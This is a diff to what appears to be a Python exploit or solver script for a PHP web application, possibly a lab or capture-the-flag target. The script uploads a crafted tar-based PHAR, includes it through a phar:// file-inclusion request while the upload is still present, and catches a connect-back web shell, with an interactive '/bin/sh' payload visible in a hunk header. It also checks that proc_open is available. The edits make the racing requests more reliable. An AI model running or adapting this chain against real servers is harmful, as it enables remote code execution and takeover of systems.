@@ -186,20 +186,29 @@ if (is_resource($process)) {
     with open(phar_path, "rb") as handle:
         phar_bytes = handle.read()
     assert len(phar_bytes) < 10000
+    # Confirm PHP can read the tar-based PHAR entry even with trailing monitoring URLs.
+    probe = subprocess.run(
+        ["php", "-r", 'echo file_get_contents("phar://" . $argv[1] . "/info.php");', phar_path],
+        check=True, stdout=subprocess.PIPE, stderr=subprocess.PIPE, text=True
+    )
+    assert "phpinfo" in probe.stdout.lower()
 
     # The uploaded tar-based PHAR has trailing URL lines. The checker treats them as
     # ordinary monitoring inputs, keeping the upload present while a second request includes it.
     upload_started = int(time.time())
-    upload_thread = threading.Thread(
-        target=lambda: session.post(
-            TARGET + "/dev/?page=checker",
-            headers=DEV_HEADERS,
-            data={"check": "Check"},
-            files={"file": ("payload.phar", phar_bytes, "application/octet-stream")},
-            timeout=35,
-        ),
-        daemon=True,
-    )
+    upload_result = {}
+    def submit_upload():
+        try:
+            upload_result["response"] = requests.post(
+                TARGET + "/dev/?page=checker",
+                headers=DEV_HEADERS,
+                data={"check": "Check"},
+                files={"file": ("payload.phar", phar_bytes, "application/octet-stream")},
+                timeout=35,
+            )
+        except Exception as error:
+            upload_result["error"] = repr(error)
+    upload_thread = threading.Thread(target=submit_upload, daemon=True)
     upload_thread.start()
     upload_hash = wait_upload_path(session, upload_started)
 
@@ -214,15 +223,18 @@ if (is_resource($process)) {
     if disabled_match:
         assert "proc_open" not in disabled_match.group(1)
 
-    include_thread = threading.Thread(
-        target=lambda: session.get(
-            TARGET + "/dev/",
-            params={"page": "phar://uploads/" + upload_hash + "/payload.phar/shell"},
-            headers=DEV_HEADERS,
-            timeout=30,
-        ),
-        daemon=True,
-    )
+    include_result = {}
+    def include_shell():
+        try:
+            include_result["response"] = requests.get(
+                TARGET + "/dev/",
+                params={"page": "phar://uploads/" + upload_hash + "/payload.phar/shell"},
+                headers=DEV_HEADERS,
+                timeout=30,
+            )
+        except Exception as error:
+            include_result["error"] = repr(error)
+    include_thread = threading.Thread(target=include_shell, daemon=True)
     include_thread.start()
     web_shell = listeners[0].wait()
     web_result = shell_command(
@@ -279,8 +291,12 @@ os.execl("/bin/sh", "sh", "-i")
     for listener in listeners:
         listener.close()
     slow_server.shutdown()
-    upload_thread.join(timeout=5)
-    include_thread.join(timeout=5)
+    upload_thread.join(timeout=25)
+    include_thread.join(timeout=25)
+    assert not upload_thread.is_alive(), "upload/checker request did not finish after the PHAR shell closed"
+    assert not include_thread.is_alive(), "PHAR include request did not finish after the shell closed"
+    assert "error" not in upload_result and upload_result["response"].status_code == 200, upload_result
+    assert "error" not in include_result and include_result["response"].status_code == 200, include_result
 
 if __name__ == "__main__":
     main()
